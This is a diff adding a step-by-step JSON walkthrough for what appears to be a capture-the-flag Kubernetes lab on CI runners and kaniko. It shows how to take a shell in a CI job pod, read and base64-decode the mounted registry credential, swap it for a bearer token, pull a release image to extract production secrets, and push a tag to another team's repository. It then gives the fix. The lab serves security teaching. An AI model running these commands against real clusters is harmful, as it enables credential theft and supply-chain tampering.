@@ -1,0 +1,74 @@
+[
+  {
+    "title": "See what the runner's ServiceAccount may do",
+    "cmd": "kubectl auth can-i --list -n ci-runners --as=system:serviceaccount:ci-runners:gitlab-runner | grep -E 'pods|secrets|services'",
+    "see": "`pods` with `[create delete get list watch]`, `pods/exec` and `pods/attach` with `[create delete get patch]`, `secrets` with `[create delete get update]`.",
+    "why": "These are the permissions GitLab documents for the Kubernetes executor. They are needed, so the question is what else lives in this namespace: whoever holds this token can start a pod that mounts any Secret here."
+  },
+  {
+    "title": "Run a normal kaniko build",
+    "cmd": "kubectl -n ci-runners delete pod kaniko-build --ignore-not-found\nkubectl apply -f lab/scenarios/k8s-15-ci-cd-runners-and-kaniko/kaniko-build.yaml\nkubectl -n ci-runners wait --for=jsonpath='{.status.phase}'=Succeeded pod/kaniko-build --timeout=180s\nkubectl -n ci-runners logs kaniko-build | grep -E 'uid=|COPY|Push'",
+    "see": "`uid=0 gid=0 groups=0`, then `COPY index.html /srv/index.html` and `Pushed registry.platform.svc.cluster.local:5000/ci-runners/webapp@sha256:...`.",
+    "why": "This is what the pipeline does on every merge: clone the project from Git, build it in user space and push it. Note the first line: the build runs as root."
+  },
+  {
+    "title": "Root, but not privileged",
+    "cmd": "kubectl -n ci-runners get pod kaniko-build -o jsonpath='privileged={.spec.containers[0].securityContext.privileged} hostPath={.spec.volumes[*].hostPath} volumes={.spec.volumes[*].name}{\"\\n\"}'",
+    "see": "`privileged= hostPath= volumes=docker-config`: no privileged flag, no host mounts, no Docker socket. The only volume is the registry credential.",
+    "why": "This is kaniko's advantage over Docker-in-Docker. The weak point is not the build tool: it is the credential in `docker-config`."
+  },
+  {
+    "title": "Get a shell in a CI job pod (simulating a malicious merge request)",
+    "cmd": "kubectl -n ci-runners exec -it deploy/runner -- sh\nid; env | grep -E 'CI_|DOCKER'",
+    "see": "`uid=100(curl_user)`, `CI_PROJECT_PATH=webapp/frontend`, `CI_JOB_NAME=unit-tests` and `DOCKER_CONFIG=/kaniko/.docker`. All following commands run inside this pod.",
+    "why": "A unit-test job for the frontend never builds images, yet the runner gave it a Docker config. In a real test this shell comes from a test merge request (agreed in the rules of engagement) or an RCE."
+  },
+  {
+    "title": "Find the registry credential",
+    "cmd": "ls -la $DOCKER_CONFIG/\ncat $DOCKER_CONFIG/config.json; echo",
+    "see": "`config.json -> ..data/config.json` (a mounted Secret) containing `{\"auths\":{\"gitea.platform.svc.cluster.local:3000\":{\"auth\":\"Y2ktcm9ib3Q6...\"}}}`.",
+    "why": "kaniko reads `/kaniko/.docker/config.json` to push. The `..data` symlink tells you it is a Kubernetes Secret mounted runner-wide, not something this job created."
+  },
+  {
+    "title": "Decode it",
+    "cmd": "AUTH=$(sed 's/.*\"auth\":\"\\([^\"]*\\)\".*/\\1/' $DOCKER_CONFIG/config.json)\nCREDS=$(echo \"$AUTH\" | base64 -d); echo \"$CREDS\"",
+    "see": "`ci-robot:ci-robot-lab-secret-4t7q`: a username and secret in clear text.",
+    "why": "The `auth` field is only base64 of `user:password`. In Harbor this would be a robot account such as `robot$release+gitlab-ci`."
+  },
+  {
+    "title": "The release registry refuses anonymous access",
+    "cmd": "R=http://gitea.platform.svc.cluster.local:3000\ncurl -si $R/v2/_catalog | grep -iE '^HTTP|www-authenticate'",
+    "see": "`HTTP/1.1 401 Unauthorized` and `Www-Authenticate: Bearer realm=\"http://gitea.platform.svc.cluster.local:3000/v2/token\",service=\"container_registry\",scope=\"*\"`.",
+    "why": "Good: unlike the open lab registry, this one checks credentials. The header tells a client where to swap a password for a bearer token (the registry token flow)."
+  },
+  {
+    "title": "Swap the robot secret for a token and look around",
+    "cmd": "TOKEN=$(curl -s -u \"$CREDS\" \"$R/v2/token?service=container_registry&scope=repository:ci-release/payments-api:pull,push\" | sed 's/.*\"token\":\"\\([^\"]*\\)\".*/\\1/')\ncurl -s -H \"Authorization: Bearer $TOKEN\" $R/v2/_catalog; echo\ncurl -s -H \"Authorization: Bearer $TOKEN\" $R/v2/ci-release/payments-api/tags/list; echo",
+    "see": "`{\"repositories\":[\"ci-release/payments-api\"]}` and `{\"name\":\"ci-release/payments-api\",\"tags\":[\"1.4.2\"]}`.",
+    "why": "The credential from a frontend test job opens the private release project of a different team."
+  },
+  {
+    "title": "Pull the release image and read what is baked in",
+    "cmd": "MT=application/vnd.docker.distribution.manifest.v2+json\ncurl -s -H \"Authorization: Bearer $TOKEN\" -H \"Accept: $MT\" $R/v2/ci-release/payments-api/manifests/1.4.2 > /tmp/manifest.json\nLAYER=$(grep -o 'sha256:[a-f0-9]*' /tmp/manifest.json | tail -1)\ncurl -sL -H \"Authorization: Bearer $TOKEN\" $R/v2/ci-release/payments-api/blobs/$LAYER | tar -xzO app/config/prod.env 2>/dev/null",
+    "see": "`DB_HOST=payments-db.prod.internal`, `DB_USER=payments` and `PAYMENTS_API_KEY=CSL{...}`. Submit the key on the right.",
+    "why": "An image is a manifest plus gzip'd tar layers you can fetch with plain HTTP. A production secret baked into a layer is a second finding."
+  },
+  {
+    "title": "Prove write access with an obviously named tag",
+    "cmd": "curl -s -o /dev/null -w '%{http_code}\\n' -X PUT -H \"Authorization: Bearer $TOKEN\" -H \"Content-Type: $MT\" --data-binary @/tmp/manifest.json $R/v2/ci-release/payments-api/manifests/1.4.2-pentest\ncurl -s -H \"Authorization: Bearer $TOKEN\" $R/v2/ci-release/payments-api/tags/list; echo\nexit",
+    "see": "`201`, then `\"tags\":[\"1.4.2\",\"1.4.2-pentest\"]`.",
+    "why": "The same request with your own manifest under `1.4.2` would replace the release. On a client test, get written approval first, record the tag and time, and ask them to delete it."
+  },
+  {
+    "title": "The fix: stop mounting the credential into every job",
+    "cmd": "kubectl -n ci-runners patch deploy runner --type=json -p '[{\"op\":\"remove\",\"path\":\"/spec/template/spec/containers/0/volumeMounts\"},{\"op\":\"remove\",\"path\":\"/spec/template/spec/volumes\"}]'\nkubectl -n ci-runners rollout status deploy/runner --timeout=90s\nkubectl -n ci-runners exec deploy/runner -- ls /kaniko/.docker/config.json",
+    "see": "`ls: /kaniko/.docker/config.json: No such file or directory`.",
+    "why": "In GitLab this means removing the runner-wide `[[runners.kubernetes.volumes.secret]]` and giving only the protected release job a credential, ideally short-lived through an OIDC ID token. Then rotate the robot secret, because it has been exposed."
+  },
+  {
+    "title": "Reset the lab for the next run",
+    "cmd": "./setup.sh --scenario k8s-15-ci-cd-runners-and-kaniko",
+    "see": "`ci-runners ready: robot user, ci-webapp/frontend repo and private ci-release/payments-api:1.4.2`.",
+    "why": "Puts the vulnerable runner back and deletes your `1.4.2-pentest` tag."
+  }
+]
